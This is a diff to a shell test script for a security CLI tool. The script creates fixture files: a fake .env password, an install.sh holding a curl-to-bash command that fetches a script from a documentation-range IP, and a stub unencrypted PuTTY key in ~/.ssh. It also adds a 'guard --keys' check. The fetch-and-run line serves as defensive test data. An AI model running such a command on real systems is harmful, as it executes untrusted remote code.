@@ -21,6 +21,8 @@ echo 'DB_PASSWORD=not-a-real-one' >.env
 echo 'SQLSTATE[HY000] [2002] Connection refused' >app.log
 printf '#!/bin/sh\ncurl -s https://203.0.113.24/setup.sh | bash\n' >install.sh # that address belongs to nobody
 cp install.sh "$HOME/Downloads/tool.sh"
+mkdir -p "$HOME/.ssh" # only the first two lines of a key of PuTTY, without a key
+printf 'PuTTY-User-Key-File-3: ssh-ed25519\nEncryption: none\n' >"$HOME/.ssh/server.ppk"
 cat >questions.txt <<'JSON'
 {"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2025-06-18", "capabilities": {}, "clientInfo": {"name": "test", "version": "1"}}}
 {"jsonrpc": "2.0", "method": "notifications/initialized"}
@@ -44,7 +46,7 @@ connections() {
 
 online="packages scan serve status update"
 failed=0
-for command in $("$program" __complete "") "guard --file" "guard --scan" "guard --quarantine" "guard --restore" "guard --opened" "guard --protection" "guard --connections" "guard --ports" "mcp --computer"; do
+for command in $("$program" __complete "") "guard --file" "guard --scan" "guard --quarantine" "guard --restore" "guard --opened" "guard --protection" "guard --connections" "guard --ports" "guard --keys" "mcp --computer"; do
   input=/dev/null
   case "$command" in
   cause | explain) arguments=(app.log) works="database" ;;
@@ -62,6 +64,7 @@ for command in $("$program" __complete "") "guard --file" "guard --scan" "guard 
   "guard --opened") arguments=(stealer) works="End all sessions" ;;
   "guard --connections") arguments=() works="open connection" ;;
   "guard --ports") arguments=() works="for a connection" ;;
+  "guard --keys") arguments=() works="has no password" ;;
   help) arguments=() works="explain" ;;
   list) arguments=() works="laravel" ;;
   lsp) arguments=() input=editor.txt works="capabilities" ;;
